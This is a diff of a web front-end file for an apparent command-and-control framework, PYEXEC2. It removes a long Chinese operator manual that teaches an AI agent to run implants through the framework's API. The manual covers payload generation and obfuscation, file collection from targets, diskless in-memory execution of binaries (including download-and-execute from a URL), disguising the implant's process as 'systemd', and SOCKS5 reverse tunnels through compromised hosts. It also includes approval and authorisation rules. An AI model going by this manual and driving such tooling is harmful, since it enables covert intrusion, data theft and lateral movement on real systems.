@@ -22,546 +22,37 @@ const NAV = [
 // Pages are mounted lazily on first visit and kept mounted afterwards so
 // unsaved editor state survives switching to another page and back.
 const KEEP_ALIVE_PAGE_IDS = ['overview', 'deploy', 'files', 'proxy', 'plugins', 'approvals', 'ai-guide', 'notebooks']
-
-const AI_GUIDE_TEXT = `PYEXEC2 AI 对接教程 v3
-
-一、当前动态环境（由本地客户端自动填写）
-- 服务端控制 API: {{SERVER_URL}}
-- 服务端协议: {{SERVER_SCHEME}}
-- 服务端 IP / 主机: {{SERVER_HOST}}
-- 服务端端口: {{SERVER_PORT}}
-- 本地 Web 客户端: {{LOCAL_WEB_URL}}
-- 项目目录: {{PROJECT_DIR}}
-- AI 客户端路径: {{AI_CLIENT}}
-- Human Token: {{HUMAN_TOKEN}}
-- AI Worker Token: {{AI_WORKER_TOKEN}}
-- AI Approval Token: {{AI_APPROVAL_TOKEN}}
-
-AI 只应访问服务端的 /api/action、/api/session、/health。
-/api/action 必须携带 Authorization: Bearer <Token>。
-不要通过本地 Web 接口 /api/notebooks、/api/drawings 或其他浏览器接口绕过控制面权限。
-
-二、Token 角色
-- Human Token: {{HUMAN_TOKEN}}
-  人类操作，绕过审批，拥有完整管理权限。
-- AI Worker Token: {{AI_WORKER_TOKEN}}
-  AI 执行操作；per_action 模式下写操作会进入审批。
-- AI Approval Token: {{AI_APPROVAL_TOKEN}}
-  审批 AI Worker 的操作；不能审批自己创建的操作。
-- AI 使用 Human Token 会破坏审批分离，不要这样做。
-- 不要输出、转发或提交 Token；Token 等同控制面钥匙。
-- 服务端每次启动都会重新生成 Human / AI Worker / AI Approval Token，并覆盖 data/server_token.txt、data/ai_token.txt、data/ai_approval_token.txt；旧 Token 立即失效。
-- 本地 Web 客户端每次启动也会重新生成 Web 路径 Token；浏览器需要使用启动日志中新的 Web URL。
-- config/web.json、clients/ai/config.json、clients/ai/approval_config.json 是客户端 Token 缓存：服务端重启后应填入新 Token；通过 Web 页面重新登录会自动更新 config/web.json。
-- AI 客户端可以在 config.json 中设置 token_file（例如 ../../data/ai_token.txt），每次运行时自动读取服务端最新轮换 Token；显式 --token 或 PYEXEC2_TOKEN 优先。
-- SOCKS5 代理地址、端口、用户名和密码不要写死；AI 必须调用 proxy.get 获取当前实时值。
-
-三、请求格式
-POST {{SERVER_URL}}/api/action
-Authorization: Bearer {{AI_WORKER_TOKEN}}
-Content-Type: application/json
-
-请求体:
-{
-  "action": "beacon.list",
-  "args": {}
+const LIST_PAGE_SIZES = [10, 20, 50, 100, 150, 200]
+const DEFAULT_LIST_PAGE_SIZE = 50
+const TUNNEL_WAIT_TIMEOUT_MS = 60000
+const BEACON_MARKER_DEFAULT_COLOR = '#4b5563'
+const BEACON_MARKER_STORAGE_KEY = 'pyexec_beacon_marker_colors_v1'
+const BEACON_LAST_VISITED_KEY = 'pyexec_last_beacon_id'
+const BEACON_MARKER_COLORS = [
+  { name: '默认灰', value: '#4b5563' },
+  { name: '黑色', value: '#111827' },
+  { name: '红色', value: '#ef4444' },
+  { name: '橙色', value: '#f97316' },
+  { name: '黄色', value: '#eab308' },
+  { name: '绿色', value: '#22c55e' },
+  { name: '青色', value: '#06b6d4' },
+  { name: '蓝色', value: '#3b82f6' },
+  { name: '紫色', value: '#8b5cf6' },
+  { name: '粉色', value: '#ec4899' },
+  { name: '棕色', value: '#a16207' },
+  { name: '白色', value: '#e5e7eb' },
+]
+function loadBeaconMarkerColors() {
+  try {
+    const parsed = JSON.parse(localStorage.getItem(BEACON_MARKER_STORAGE_KEY) || '{}')
+    return parsed && typeof parsed === 'object' && !Array.isArray(parsed) ? parsed : {}
+  } catch { return {} }
 }
 
-成功返回:
-{"status":"ok","data":...}
+const AI_GUIDE_STORAGE_KEY = 'pyexec_ai_guide_template'
+const AI_GUIDE_TEXT = `PYEXEC2 AI 操作手册
 
-需要审批时返回:
-{"status":"approval_required","approval":{"id":"appr_xxx",...}}
-
-错误返回:
-{"status":"error","error":"..."}
-
-四、常用只读 Action
-- server.status                 查看服务端状态和监听器
-- server.capabilities           查看全部 Action 与当前角色能力
-- server.config.get             查看审批模式
-- server.report                 生成服务端报告
-- audit.tail                    查看审计事件尾部
-- beacon.list                   列出 Beacon；include_removed=true 可包含已移除
-- beacon.show                   参数 beacon_id
-- task.list                     查看任务；可传 beacon_id
-- task.show                     参数 task_id
-- result.get                    查看任务结果；参数 task_id
-- listener.list                 查看监听器
-- listener.protocols            查看传输协议
-- listener.show                 查看单个监听器
-- plugin.list                   查看插件；可传 kind/platform
-- plugin.show                   查看插件详情
-- plugin.help                   查看插件中文功能说明、参数和示例；参数 query、platform、kind
-- plugin.help.get               查看指定插件的同目录 Help、原始 JSON 与 quick 快速操作定义
-- plugin.help.save              保存同目录 Help（Human/审批写操作；Help 不下发到目标）
-- plugin.help.reset             删除同目录 Help 并回退旧帮助/自动帮助
-- ui.snapshot                   一次返回仪表盘紧凑快照（Web 前端定时刷新使用，减少多次 action 请求）
-- group.list                    查看 Beacon 分组
-- auto.global.get               查看全舰队自动命令
-- payload.list                  查看活动载荷
-- payload.show                  查看载荷详情
-- approval.list                 参数 status=pending/all
-- approval.pending              查看待审批
-- approval.show                 参数 approval_id
-- file.artifact.list            查看服务端文件列表
-- file.artifact.show            查看文件元数据
-- file.ticket.list              查看文件传输 Ticket
-- file.settings.get             查看文件管理设置
-- data_plane.get                查看 61325 数据面监听状态、端口和 public_url
-- data_plane.access_logs        查看数据面访问日志；参数 limit=1..1000
-- onboard.rules.list            查看上线校验规则
-- onboard.registrations.list    查看已注册实例
-- proxy.get                     查看 SOCKS5 代理完整配置、完整密码、运行状态、路由、Beacon 隧道、活跃连接、指标与事件（AI 也可取得完整密码；默认不读取已收纳 Beacon，可传 include_stashed=true）
-- proxy.logs                    查看代理事件日志；参数 limit=1..500
-- proxy.beacon.list             查看 Beacon 代理隧道状态列表
-- proxy.beacon.status           查看指定 Beacon 的代理隧道/连接/任务状态；参数 beacon_id
-- proxy.connection.list         查看全部活跃 SOCKS5 连接
-
-五、常用写 Action
-- task.create                   参数 beacon_id, plugin, args
-- script.run                    参数 beacon_id, source
-- task.cancel                   参数 task_id
-- beacon.note                   参数 beacon_id, note
-- beacon.stash                  参数 beacon_id, stashed
-- beacon.settings               修改 Beacon 运行参数
-- beacon.stop_queue             停止 Beacon 当前排队任务
-- beacon.order.set              设置 Beacon 顺序
-- beacon.clear / beacon.clear_all
-- group.create / group.update / group.delete
-- group.batch_dispatch          参数 group_id, tasks
-- auto.global.set               设置所有 Beacon 上线时执行的全局自动命令
-- payload.generate_registration 生成注册载荷（双阶段注册/校验/领取正式载荷）；max_instances 为 1..4294967295
-- payload.generate_onetime      生成一次性载荷（固定 beacon_id/token；单次请求领取正式载荷；同身份存活时重复进程自动退出）
-- payload.revoke / payload.rotate / payload.ttl / payload.obfuscate
-- onboard.rules.add / update / delete
-- file.artifact.delete          删除服务端文件
-- file.ticket.create / update / delete / delete_invalid
-- file.settings.set             修改文件管理设置
-- file.collect                  收集目标文件到服务端
-- file.push                     下发服务端文件到目标
-- file.memexec                  将服务端文件下发到载荷内存执行
-- proxy.logs.clear               清空代理事件列表；参数 {}；只清空内存事件，不影响隧道、连接和代理配置
-- proxy.config.set              保存并校验代理配置；apply=true 时重启/启动代理监听；支持部分字段深合并
-- proxy.start / proxy.stop       启动 / 停止 SOCKS5 客户端监听和 Beacon 反向隧道监听；stop 会断开全部连接/隧道并取消隧道长任务
-- proxy.password.reset           重置 SOCKS5 密码；不传 password 时自动生成随机密码
-- proxy.beacon.select            设置路由模式；mode=auto 或 fixed（fixed 必须带 beacon_id）
-- proxy.beacon.start / stop      为指定 Beacon 启动 / 停止 socks 反向隧道长任务
-- proxy.connection.close / close_all  关闭单个或全部活跃 SOCKS5 连接；close_all 可带 beacon_id 过滤
-- file.upload / file.upload_chunk
-- data_plane.start / stop / apply
-- data_plane.access_logs.clear  一键清空全部访问日志
-- listener.create / start / restart / stop / remove / delete
-- plugin.create / save / delete / reload
-- protocol.upgrade              将 Beacon 升级到其他监听器/协议
-- maintenance.cleanup / maintenance.logs.cleanup
-- tls.self_signed
-- approval.approve / reject / approve_all / reject_all
-  只能由 Human 或 AI Approval Token 调用
-
-五-A、上线校验规则管理
-- 先用 plugin.list kind=server 查看可用插件，过滤 manifest.onboarding=true 的插件。
-- 规则字段：name、plugin、allow_pattern、deny_pattern、threshold_operator、threshold_value、enabled。
-- plugin 字段必须填写 plugin.list 返回的 name（英文插件 ID），不要填写中文 display_name。
-- 允许和拒绝正则属于同一条规则，必须同时满足：命中拒绝则失败；允许非空但未命中则失败。
-- 数值阈值支持 >、>=、<、<=、==、!=；仅数值型插件使用。
-- 规则示例：
-  {"action":"onboard.rules.add","args":{"name":"CPU 下限","plugin":"onboard_cpu","allow_pattern":"","deny_pattern":"","threshold_operator":">=","threshold_value":2,"enabled":true}}
-- 修改/删除规则后应重新 onboard.rules.list 核对实际状态，不要伪造执行结果。
-
-五-B、文件管理
-- /p 载荷下载、/u 文件上传、/d 文件下载共用同一个数据面监听端口。
-- 数据面关闭时，载荷下载、文件上传、文件下载全部不可用；载荷生成也会被服务端拒绝。
-- 生成载荷、file.collect、file.push、file.memexec 前，AI 应先调用 data_plane.get 检查 status=listening。
-- 服务端文件字段为 storage_folder + storage_filename，页面显示为 /<storage_folder>/<storage_filename>。
-- file.collect：让目标 Beacon 把本地路径上传到服务端。
-- file.push：让目标 Beacon 从服务端下载指定 artifact 到目标路径。
-- file.memexec：让目标 Beacon 下载服务端 artifact 到内存并直接执行，不写目标磁盘。
-- file.memexec 参数：
-  {"action":"file.memexec","args":{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","compress":true,"timeout":60,"argv":["--foo","bar"]}}
-  argv 可传字符串或字符串数组；argv0 可覆盖程序名；timeout=0 表示不限制。
-- file.memexec 工作流：
-  1. 服务端读取 artifact，可选 zlib 压缩
-  2. 生成一次性临时下载 artifact 和一次性 Ticket
-  3. Beacon 通过 61325 下载到内存
-  4. Linux 使用 os.memfd_create，通过 /proc/self/fd/<fd> 执行 ELF
-  5. Windows 在当前 Beacon 进程内反射式加载 PE，不创建子进程；支持 argv 传参和 stdout 捕获，PE 退出只结束 PE 线程，不会终止 Beacon
-  6. 返回 memory_only=true、loader、exit_code、sha256、output（stdout 捕获）、timed_out
-  7. 临时下载 artifact 和 Ticket 自动失效清理
-- AI 不应把文件内容或大文件 Base64 放进模型上下文；文件传输只返回 artifact_id、大小、SHA-256、任务 ID 和状态。
-- Ticket 不绑定 artifact_id：
-  * 上传 Ticket：PUT /u/<ticket>/，并带 X-File-Name 头
-  * 下载 Ticket：GET /d/<ticket>/<storage_folder>/<storage_filename>
-  * 错误路径、过期 Ticket、IP 不在白名单统一返回 401 + 0 字节
-- max_uses=1 一次性；max_uses>1 允许 N 次；max_uses=0 无限次数。
-- ttl_seconds=0（expires_at=0）表示无限有效期；无限次数和无限有效期是两个独立选项。
-- 每个 Ticket 独立保存 allowed_ips，修改一个 Ticket 不影响其他 Ticket。
-- 浏览器上传/下载走本地 Web 认证接口；AI 不应尝试接触浏览器文件内容。
-
-五-C、数据面访问日志
-- 记录 61325 的所有 GET / POST / PUT 请求，包括 /p 载荷下载、/u 上传、/d 下载、未命中路由和 401 拒绝。
-- 未命中请求仍保持 401 / 0 字节响应；POST / PUT 请求体仅保留前 4KB 预览。
-- 查看日志：
-  {"action":"data_plane.access_logs","args":{"limit":200}}
-- AI Worker 读取日志时会自动脱敏 Token、payload token 和路径敏感值；不要尝试还原或输出原始 Token。
-- 清空全部访问日志：
-  {"action":"data_plane.access_logs.clear","args":{}}
-- 只有在用户明确要求清空日志时才执行 data_plane.access_logs.clear；该操作不可恢复。
-
-五-D、插件显示名与调用 ID
-- plugin.list 返回 name 与 display_name 两个字段：
-  * name：英文插件 ID，例如 linux/lcat、lmemexec、onboard_cpu，供 task.create、onboard.rules 等 API 使用。
-  * display_name：中文显示名，例如 Linux 读取文件、Linux 内存执行 ELF，仅供人类界面识别。
-- AI 调用 Action 时必须使用 name，不要使用中文 display_name。
-- 插件下发给载荷的源码会被自动净化为 ASCII-only；插件清单中文只用于服务端显示。
-
-五-E、SOCKS5 反向代理（socks）完整使用与排障
-
-1. 架构与端口
-- 服务端同时维护两个监听端口：
-  * SOCKS5 客户端入口：默认 0.0.0.0:1080，对外显示 socks5://<主机>:<端口>
-  * Beacon 反向隧道入口：默认 0.0.0.0:1081，对外显示 tcp://<主机>:<端口>；启用 TLS 时显示 tls://
-- 数据路径：SOCKS5 客户端 → 服务端 SOCKS5 端口 → 服务端反向隧道端口 → Beacon 的 socks 长任务 → 目标主机/端口。
-- Beacon 端由 socks 长任务插件执行（Linux 实际为 lsocks，Windows 实际为 wsocks），使用 PXS1 二进制多路复用，支持 HMAC 会话握手、心跳、流控和隧道池；目标端纯内存运行，不写盘、不创建锁文件。
-- 代理监听和 Beacon 隧道是两个独立生命周期：先启动代理监听，再为在线 Beacon 启动反向隧道；只启动 proxy.start 不会自动为所有 Beacon 建隧道。
-- 默认端口以代理管理页和 proxy.get 为准；不要与 61324 控制面、61325 数据面混淆，也不要在代码中硬编码 1080/1081。
-
-2. 关键配置字段（proxy.get 的 config）
-- socks.host / socks.port：SOCKS5 客户端监听地址和端口
-- socks.public_host：客户端可访问的对外主机；留空时自动探测服务端 IP
-- socks.auth_required：是否要求 SOCKS5 用户名/密码；true 时密码不能为空
-- socks.username / socks.password：默认用户名 socks；密码可通过 proxy.password.reset 轮换
-- socks.allowlist：允许连接 SOCKS5 端口的客户端 IP/CIDR 列表；["*"] 或空值表示允许全部
-- socks.max_connections：SOCKS5 并发连接上限，1..65535
-- socks.idle_timeout_seconds：空闲超时；0 表示不限制
-- tunnel.host / tunnel.port：Beacon 反向隧道监听地址和端口
-- tunnel.public_host：Beacon 可回连的对外地址；留空时自动探测
-- tunnel.allowlist：允许回连隧道端口的 Beacon 来源 IP/CIDR；["*"] 或空值表示允许全部
-- tunnel.tls_enabled：是否为反向隧道启用 TLS（使用服务端 server.crt/server.key，Beacon 校验 ca.crt）
-- tunnel.pool_size_per_beacon：每个 Beacon 建立的反向隧道池大小，1..8，默认 2
-- tunnel.max_tunnels_per_beacon：每 Beacon 最大隧道数，1..8
-- tunnel.max_streams_per_tunnel：单隧道最大并发流，1..4096，默认 512
-- tunnel.heartbeat_seconds / handshake_timeout_seconds / idle_timeout_seconds：心跳、握手和目标隧道空闲超时
-- routing.mode：auto 或 fixed；fixed 时 default_beacon_id 必填
-- limits.stream_window_bytes / connection_window_bytes / connect_timeout_seconds：流控窗口与目标连接超时
-- socks.port 与 tunnel.port 必须不同，且不能与控制面/数据面端口冲突；配置修改后需要应用才能生效。
-
-3. AI 标准操作流程
-步骤 1：读取实时状态
-  {"action":"proxy.get","args":{}}
-  重点字段：running、enabled、socks.public_url、socks.username、socks.password、tunnel.public_url、routing、beacons、connections、metrics、events。
-  proxy.get 按当前部署要求对 Human 和 AI 都返回完整密码；AI 只在用户需要时使用，不要写入持久日志或无关报告。
-
-步骤 2：启动或修改代理
-- 已有配置，直接启动：
-  {"action":"proxy.start","args":{}}
-- 修改并应用配置：
-  {"action":"proxy.config.set","args":{"apply":true,"config":{"enabled":true,"socks":{"port":1080,"auth_required":true,"username":"socks","password":"<密码>","allowlist":["*"],"max_connections":256},"tunnel":{"port":1081,"allowlist":["*"],"pool_size_per_beacon":2,"max_tunnels_per_beacon":8,"max_streams_per_tunnel":512,"heartbeat_seconds":10,"tls_enabled":false},"routing":{"mode":"auto","default_beacon_id":""}}}}
-  config 支持部分字段深合并；apply=true 时，若当前在运行会先停止再按 enabled 状态重新启动；只有 enabled=true 才会自动启动。
-- 轮换密码：
-  {"action":"proxy.password.reset","args":{}}
-  不传 password 时服务端生成随机密码；旧密码对新连接立即失效，现有已建立连接不受影响。
-
-步骤 3：确认 Beacon 在线
-  {"action":"beacon.list","args":{}}
-  只选择 status=online 的 beacon_id，不要猜测或使用离线 Beacon。
-
-步骤 4：为 Beacon 启动 socks 反向隧道
-  {"action":"proxy.beacon.start","args":{"beacon_id":"beacon_xxx"}}
-- 这是写操作，per_action 模式下可能返回 approval_required。
-- 服务端会创建 plugin=socks 的长任务，并自动生成 session_id、secret、tunnel_host、tunnel_port、pool_size 等参数；AI 不要手工构造 socks 插件 args。
-- 返回中包含 beacon_id、session_id、task、tunnel_public_url、pool_size、reused。
-- 已有有效隧道时通常直接复用（reused=true）。
-- 这是长任务，运行期间不会进入 succeeded；不要等待它结束，应轮询 proxy.get 或 proxy.beacon.status 直到该 Beacon 的 tunnels>=1 且 connected=true。
-
-步骤 5：路由选择
-- auto（默认）：在所有已连接 Beacon 中，自动选择活跃流数量最少的 Beacon。
-- fixed：先指定默认 Beacon，再建立隧道：
-  {"action":"proxy.beacon.select","args":{"mode":"fixed","beacon_id":"beacon_xxx"}}
-  恢复自动：
-  {"action":"proxy.beacon.select","args":{"mode":"auto"}}
-- 单连接级指定 Beacon：在启用 SOCKS 认证时，SOCKS5 用户名填写 socks:<BeaconID>（如果 socks.username 被改为其它值，则填写 <username>:<BeaconID>），密码仍填 socks.password。
-  注意：关闭 socks.auth_required 时没有用户名握手，不能使用单连接 Beacon 提示。
-- 已建立的 TCP 连接不会因路由切换而迁移；需要断开后让客户端重连。
-- 已收纳（stashed）的 Beacon 默认不会出现在 proxy.get / 代理管理“路由与活跃 Beacon”列表中；需要显式读取时可传 include_stashed=true。恢复收纳请到 Beacon 页面操作。
-- fixed 目标没有可用隧道时 SOCKS 代理会拒绝连接并记录 proxy.socks_route_failed；单连接指定不存在的 Beacon 同样失败。
-
-步骤 6：客户端连接
-- 服务端 SOCKS5 地址以 proxy.get 返回的 socks.public_url 为准，例如 socks5://SERVER_IP:1080。
-- 标准认证连接示例（curl 只建议使用不含冒号的用户名）：
-  curl --socks5-hostname SERVER_IP:1080 --proxy-user 'socks:PASSWORD' http://TARGET/
-- 遇到带冒号的用户名 socks:<BeaconID> 时，不同客户端解析规则不同；curl 可能把冒号当作用户名/密码分隔符。需要单连接指定 Beacon 时，应使用支持直接发送原始 SOCKS5 用户名/密码的客户端，或使用 proxy.beacon.select 固定路由。
-- SOCKS5 支持 IPv4、IPv6 和域名目标；域名在 Beacon 端解析。
-- 只有 proxy.get 显示该 Beacon tunnels>=1 时客户端才可连通；否则会收到连接失败。
-
-步骤 7：查看连接、停止隧道、排障
-- 查看活跃连接：
-  {"action":"proxy.connection.list","args":{}}
-  返回字段包括 id（pxs_ 前缀）、client、target、beacon_id、tunnel_index、state、opened_at、duration_seconds、bytes_up、bytes_down。
-- 关闭单个连接：
-  {"action":"proxy.connection.close","args":{"connection_id":"pxs_xxxxxxxx"}}
-- 关闭某 Beacon 的全部连接：
-  {"action":"proxy.connection.close_all","args":{"beacon_id":"beacon_xxx"}}
-- 查看某 Beacon 代理状态：
-  {"action":"proxy.beacon.status","args":{"beacon_id":"beacon_xxx"}}
-- 停止某 Beacon 的隧道和长任务：
-  {"action":"proxy.beacon.stop","args":{"beacon_id":"beacon_xxx"}}
-  返回 cancelled_tasks；只影响该 Beacon，其他 Beacon 隧道不受影响。
-- 停止整个代理服务：
-  {"action":"proxy.stop","args":{}}
-  会关闭 SOCKS5 与隧道监听、断开全部连接、关闭全部隧道、取消全部隧道长任务，并持久化 enabled=false；除非用户明确要求，否则不要执行。
-- 查看代理日志：
-  {"action":"proxy.logs","args":{"limit":200}}
-  也可直接查看 proxy.get 的 events。清空代理事件：
-  {"action":"proxy.logs.clear","args":{}}
-  该操作只清空内存中的代理事件列表，不影响隧道、活跃连接、配置或指标；只有用户明确要求清空事件时才执行。常见事件：
-  * proxy.started / proxy.stopped
-  * proxy.tunnel_connected / proxy.tunnel_disconnected / proxy.tunnel_rejected
-  * proxy.socks_rejected（客户端白名单或 max_connections）
-  * proxy.socks_auth_failed（用户名或密码错误）
-  * proxy.socks_route_failed（无可用隧道、fixed 目标不可用或 Beacon 提示不存在）
-  * proxy.socks_open_failed / proxy.socks_error（目标连接失败或协议错误）
-  * proxy.connection_opened / proxy.connection_closed / proxy.connections_closed_all
-  * proxy.password_reset / proxy.beacon_tunnel_started / proxy.beacon_tunnel_stopped
-
-4. 常见故障判断
-- 启动隧道报“代理未启动”：先 proxy.start 并确认 proxy.get.running=true。
-- 启动隧道报“Beacon 不在线”：先用 beacon.list 确认 online；离线 Beacon 无法建立反向隧道。
-- 隧道启动后 tunnels=0：检查 tunnel.allowlist、Beacon 到 tunnel.public_url 的网络连通性、tunnel.tls_enabled 证书配置，以及对应 socks 长任务 task.show 的错误。
-- SOCKS 认证失败：检查 socks.username / socks.password；指定 Beacon 时格式必须是 <username>:<BeaconID>。
-- SOCKS 路由失败：确认目标 Beacon 的 tunnels>0；fixed 模式检查 routing.default_beacon_id；auto 模式确认至少一个 Beacon 已连接。
-- 目标连接超时/拒绝：检查 limits.connect_timeout_seconds、Beacon 到目标主机端口的网络和 DNS。
-- 连接数被拒绝：检查 socks.max_connections 与 tunnel.max_streams_per_tunnel。
-- 隧道频繁重连：检查心跳间隔、网络稳定性、tunnel.tls_enabled 和服务端时间/证书。
-
-5. SOCKS 操作安全边界
-- proxy.start、proxy.stop、proxy.config.set、proxy.password.reset、proxy.beacon.start/stop/select、proxy.connection.close/close_all 都是写操作，必须遵守审批与用户授权。
-- 不要猜测密码、端口或 Beacon ID；一律从 proxy.get / beacon.list 读取。
-- 修改端口、停止代理、关闭连接或轮换密码前，要明确说明对现有连接的影响。
-- 不要停止或修改不属于当前任务范围的 Beacon 隧道。
-- 将密码交给用户时说明仅用于当前会话，并提示轮换后旧密码立即失效。
-
-六、常见任务流程
-1. 查在线 Beacon：
-   {"action":"beacon.list","args":{}}
-   只选择 status=online 的 beacon_id，不要猜测 ID。
-
-2. 下发任务：
-   {"action":"task.create","args":{"beacon_id":"beacon_xxx","plugin":"pwd","args":{}}}
-
-3. 轮询任务：
-   {"action":"task.show","args":{"task_id":"task_xxx"}}
-   状态：queued -> dispatched -> succeeded / failed / cancelled
-
-4. 读取结果：
-   succeeded 时读取 data.output 和 data.result.data
-   failed 时读取 data.error
-   queued 很久表示 Beacon 未回连或离线，不要谎称已执行
-
-5. 内存执行测试流程：
-   - 先确认 data_plane.get status=listening
-   - 确认 file.artifact.list 中目标 artifact 存在
-   - 调用 file.memexec 并记录 task_id
-   - 轮询 task.show，核对 data.result.data.memory_only、loader、exit_code 和 output
-
-6. SOCKS5 反向代理流程：
-   - proxy.get 读取 running、socks.public_url、tunnel.public_url、routing、beacons
-   - 代理未启动时执行 proxy.start，或 proxy.config.set 带 apply=true
-   - beacon.list 选择 status=online 的 beacon_id
-   - proxy.beacon.start 为该 Beacon 启动 socks 反向隧道长任务
-   - 轮询 proxy.get 或 proxy.beacon.status，直到 tunnels>=1 且 connected=true
-   - 使用 socks.public_url 连接目标；需要时用 proxy.connection.list / close_all 管理连接
-   - 完整参数、路由、认证、排障和示例见五-E节
-
-七、平台命令解析
-- AI 可以直接下发基础命令，不必手写 l/w 前缀：
-  pwd, ls, cat, ps, sysinfo, whoami, env,
-  mkdir, rm, mv, cp, tail, tee, dd, find, grep,
-  ping, nmap, exec, python, settings, tasks, killtask, upgrade, fork, processhide, portfwd, memexec
-- 服务端按 Beacon.platform 自动解析：
-  Linux -> l 开头实现
-  Windows -> w 开头实现
-- 例如 Linux Beacon 发 cd -> 实际 lcd；Windows Beacon 发 cd -> 实际 wcd
-- socks 是特殊代理命令：
-  * Beacon 终端里的 socks start / socks stop / socks status 分别对应 proxy.beacon.start / proxy.beacon.stop / proxy.beacon.status。
-  * socks 实际植入插件为 Linux lsocks、Windows wsocks，由 proxy.beacon.start 自动创建长任务并注入 session_id/secret/tunnel_host 等参数；AI 不要手工 task.create plugin=socks。
-  * AI 应直接使用 proxy.* Action 管理代理，不要只通过终端文本模拟。
-
-八、常用命令参数
-- pwd: {}
-- ls: {"path":"/tmp"}
-- cat: {"path":"/etc/hosts"}
-- tail: {"path":"/var/log/syslog","lines":50}
-- find: {"path":"/tmp","pattern":"*.log"}
-- grep: {"path":"/tmp","pattern":"error"}
-- exec: {"command":"id"}
-  Windows 默认不经过 cmd/PowerShell：内置命令在进程内执行，外部程序按 Windows 命令行解析后直接 CreateProcess；也可显式传 {"shell":"cmd"} 或 {"shell":"powershell"}
-  例如 Windows PowerShell：exec: {"command":"Get-ChildItem C:\\","shell":"powershell"}
-  命令行写法：exec --shell cmd dir C:\ 或 exec --shell powershell Get-ChildItem C:\
-- ping: {"host":"127.0.0.1"}
-- nmap: {"host":"127.0.0.1","ports":"22,80,443"}
-- tasks: {}
-- killtask: {"task_id":"task_xxx"}
-- settings: {"fast_interval":4,"slow_interval":20,"current_interval":7,"jitter":0.1,"finish_delay":2,"max_concurrent_tasks":3}
-  settings 未提供的字段保持原值
-- upgrade: {"host":"10.0.0.5","port":9001,"protocol":"tcp","key":"<base64 32字节>","token":"<可选>"}
-- fork: {}
-- processhide: {"new_name":"systemd"}
-- portfwd: {"port":8888,"target":"10.0.0.5:80"}
-  target 也支持域名:端口、http://example.com:8080、https://example.com:443
-  停止：{"op":"stop","forward_id":"pf_xxx"}；查看：{"op":"list"}
-- socks: 不要直接 task.create；统一使用 proxy.beacon.start / stop / status、proxy.get、proxy.logs 等代理 Action（详见五-E节）
-- memexec: {"path":"C:\\temp\\program.exe"}  # 读取本地路径到内存执行（Linux=ELF，Windows=PE EXE）
-- memexec: {"path":"C:\\temp\\program.exe","argv":"--config C:\\temp\\a.json --verbose"}  # 传给程序参数
-- memexec: {"url":"http://server/program.exe","argv":["--foo","bar"]}  # 从 URL 下载到内存执行并传参
-- 服务端文件模式：先 file.artifact.list 取 artifact_id，再调用
-  {"action":"file.memexec","args":{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","compress":true,"timeout":60}}
-- memexec 可选 timeout=60、max_bytes、compression=zlib/gzip、argv（字符串或字符串数组）、argv0；timeout=0 表示不限制，最大 86400 秒
-- Linux 内存执行使用 memfd，不在目标磁盘落地；Windows 在 Beacon 进程内反射式加载 PE，不创建子进程，支持 argv 传参和 stdout 捕获，PE 退出只结束 PE 线程，不会终止 Beacon。
-- 相关插件命令：Linux lmemexec，Windows wmemexec；AI 可继续使用 memexec 基础命令，由服务端按平台解析。
-
-九、AI 审批规则
-- AI 每次调用 c2_action 必须携带 note 备注，简明说明“要做什么、为什么做、预期结果”。
-- note 仅用于审批，不下发到载荷。
-- all_allow：AI Worker 可直接执行写操作。
-- per_action：AI Worker 写操作返回 approval_required。
-- AI Worker 不能调用 approval.approve/reject。
-- AI Approval Token 可以审批 AI Worker 创建的操作，但不能审批自己创建的操作。
-- Human Token 可审批，也可绕过审批。
-- 审批后服务端才真正执行原 Action。
-- 内置 AI Agent 在等待审批时会自动暂停；不要重复提交同一写操作。
-
-十、全舰队自动命令与分组
-- auto.global.set 设置的命令对所有 Beacon 生效，不论分组。
-- 自动命令在 Beacon 回连时串行执行：一条完成后再取下一条。
-- group.batch_dispatch 是手动批量下发，只对组内当前在线 Beacon 创建普通任务。
-- group.batch_tasks 不会在回连时自动执行。
-- 分组只负责成员管理和手动批量任务。
-
-十一、文件与载荷
-- 文件读取结果可能很大，服务端会分片传输并完整重组。
-- 文件上传使用 file.upload_chunk，每次建议 8KB 数据。
-- 单次 task 下发载荷有 20KB transport 限制。
-- 大型文件不要放在单次 task args 中，使用分片。
-- payload.generate_registration / payload.generate_onetime 生成的载荷只在活动载荷注册表中保留。
-- {{SERVER_URL}}/p/<payload-token> 是载荷下载 URL，不是 AI 控制 API。
-- 数据面 /p、/u、/d 的行为和访问记录可通过 data_plane.get、data_plane.access_logs 查看。
-- Windows wmemexec 已支持自定义 argv 与 stdout 捕获；PE 仍在宿主 Beacon 进程内执行，来源不明或不兼容的 PE 仍可能影响 Beacon 稳定性，必须先确认 artifact 来源和 SHA-256。
-- Linux lmemexec 与 Windows wmemexec 都不创建子进程、不写目标磁盘；执行结果中的 output 为捕获的标准输出。
-
-十二、安全与操作边界
-- 不要把 Token 放入提示词、日志、报告或聊天内容。
-- 不要尝试绕过审批或使用 Human Token 冒用人类。
-- 不要对未授权目标执行任务。
-- 不要移除/修改不属于当前任务范围的 Beacon 或数据。
-- data_plane.access_logs.clear、file.artifact.delete、beacon.clear_all 等不可恢复操作必须先得到用户明确授权。
-- proxy.stop、proxy.config.set、proxy.password.reset、proxy.connection.close_all、proxy.beacon.stop 会影响现有连接/隧道/服务，执行前必须确认用户授权与目标范围。
-- proxy.get 会返回 SOCKS5 完整密码；仅在用户明确要求时输出，不要写入持久日志、报告或无关上下文。
-- 发现 offline、approval_required、传输错误时明确报告，不要假装成功。
-
-十三、AI 客户端命令示例
-python3 {{AI_CLIENT}} --action server.status
-python3 {{AI_CLIENT}} --action beacon.list
-python3 {{AI_CLIENT}} --action task.create --args '{"beacon_id":"beacon_xxx","plugin":"pwd","args":{}}'
-python3 {{AI_CLIENT}} --action script.run --args '{"beacon_id":"beacon_xxx","source":"print(\\"hello\\")\\n__result__={\\"ok\\":true}"}'
-python3 {{AI_CLIENT}} --action task.show --args '{"task_id":"task_xxx"}'
-python3 {{AI_CLIENT}} --wait-task task_xxx --timeout 60
-python3 {{AI_CLIENT}} --action file.artifact.list
-python3 {{AI_CLIENT}} --action file.memexec --args '{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","compress":true,"timeout":60}'
-python3 {{AI_CLIENT}} --action proxy.get
-python3 {{AI_CLIENT}} --action proxy.beacon.start --args '{"beacon_id":"beacon_xxx"}'
-python3 {{AI_CLIENT}} --action proxy.beacon.status --args '{"beacon_id":"beacon_xxx"}'
